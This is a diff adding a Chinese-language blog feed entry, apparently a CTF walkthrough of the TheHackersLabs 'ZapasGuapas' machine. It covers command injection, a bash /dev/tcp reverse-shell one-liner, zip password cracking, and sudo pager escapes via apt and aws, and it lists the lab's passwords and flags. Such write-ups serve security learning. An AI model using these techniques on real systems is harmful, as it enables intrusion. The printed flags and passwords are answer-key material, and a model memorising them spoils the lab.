@@ -10,7 +10,25 @@
   <rights>All rights reserved 2026, from-zhx</rights>
   <subtitle>坚持到最后的胜利</subtitle>
   <title>云深不知处</title>
-  <updated>2026-12-14T09:02:22.115Z</updated>
+  <updated>2026-12-23T03:41:51.956Z</updated>
+  <entry>
+    <author>
+      <name>from-zhx</name>
+    </author>
+    <category term="TheHackersLabs-categories-Web" scheme="https://from-zhx.github.io/tags/TheHackersLabs-categories-Web/"/>
+    <content>
+      <![CDATA[<p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261215181321765.png" alt="image-20261215181321765"></p><p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261216101707005.png" alt="image-20261216101707005"></p><p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261216101736558.png" alt="image-20261216101736558"></p><h1 id="nmap"><a href="#nmap" class="headerlink" title="nmap"></a>nmap</h1><p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261216102728214.png" alt="image-20261216102728214"></p><h1 id="80"><a href="#80" class="headerlink" title="80"></a>80</h1><p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261216103001520.png" alt="image-20261216103001520"></p><p>gobuster</p><p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261216103739317.png" alt="image-20261216103739317"></p><p>login.html</p><p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261216104505586.png" alt="image-20261216104505586"></p><p>前端源码</p><p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261216105134536.png" alt="image-20261216105134536"></p><p>发现输入框中的内容是直接传给run_command.php的，这个文件名提示：运行命令；</p><p>env</p><p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261216111018154.png" alt="image-20261216111018154"></p><h1 id="反弹shell"><a href="#反弹shell" class="headerlink" title="反弹shell"></a>反弹shell</h1><p>&#x2F;bin&#x2F;bash -c “&#x2F;bin&#x2F;bash -i &gt;&amp; &#x2F;dev&#x2F;tcp&#x2F;192.168.1.113&#x2F;443 0&gt;&amp;1”</p><p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261216113902287.png" alt="image-20261216113902287"></p><p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261216113940646.png" alt="image-20261216113940646"></p><p>只有root可以读取user.txt</p><p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261216114021002.png" alt="image-20261216114021002"></p><p>&#x2F;home&#x2F;pronike&#x2F;nota.txt提示：我认为这是由于我的密码被盗取</p><p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261223110415172.png" alt="image-20261223110415172"></p><p>&#x2F;opt中存在一个importante.zip文件，将其scp回去进行john爆破zip密码：hotstuff</p><p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261223111433001.png" alt="image-20261223111433001"></p><p>解压得到pronike用户的密码：pronike11</p><h1 id="22"><a href="#22" class="headerlink" title="22"></a>22</h1><p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261223111722986.png" alt="image-20261223111722986"></p><h1 id="提权至用户-proadidas"><a href="#提权至用户-proadidas" class="headerlink" title="提权至用户-proadidas"></a>提权至用户-proadidas</h1><p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261223111808963.png" alt="image-20261223111808963"></p><p>sudo -u proadidas apt changelog apt</p><p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261223112307334.png" alt="image-20261223112307334"></p><p>加载完毕后输入!&#x2F;bin&#x2F;sh</p><p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261223112423456.png" alt="image-20261223112423456"></p><h1 id="继续提权-root"><a href="#继续提权-root" class="headerlink" title="继续提权-root"></a>继续提权-root</h1><p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261223112559686.png" alt="image-20261223112559686"></p><p>sudo aws help</p><p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261223113224186.png" alt="image-20261223113224186"></p><p>!&#x2F;bin&#x2F;sh</p><p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261223113350739.png" alt="image-20261223113350739"></p><h1 id="find-flag"><a href="#find-flag" class="headerlink" title="find-flag"></a>find-flag</h1><p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261223113459138.png" alt="image-20261223113459138"></p><p>userFLAG：f3e431cd1129e9879e482fcb2cc151e8</p><p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261223113536268.png" alt="image-20261223113536268"></p><p>rootFLAG：8248277d23437d00d019be05054259d2</p>]]>
+    </content>
+    <id>https://from-zhx.github.io/2026/12/15/TheHackersLabs-ZapasGuapas/</id>
+    <link href="https://from-zhx.github.io/2026/12/15/TheHackersLabs-ZapasGuapas/"/>
+    <published>2026-12-15T10:12:49.000Z</published>
+    <summary>
+      <![CDATA[<p><img src="/images/TheHackersLabs-ZapasGuapas/image-20261215181321765.png" alt="image-20261215181321765"></p>
+<p><img src="/images/TheHack]]>
+    </summary>
+    <title>TheHackersLabs-ZapasGuapas</title>
+    <updated>2026-12-23T03:41:51.956Z</updated>
+  </entry>
   <entry>
     <author>
       <name>from-zhx</name>
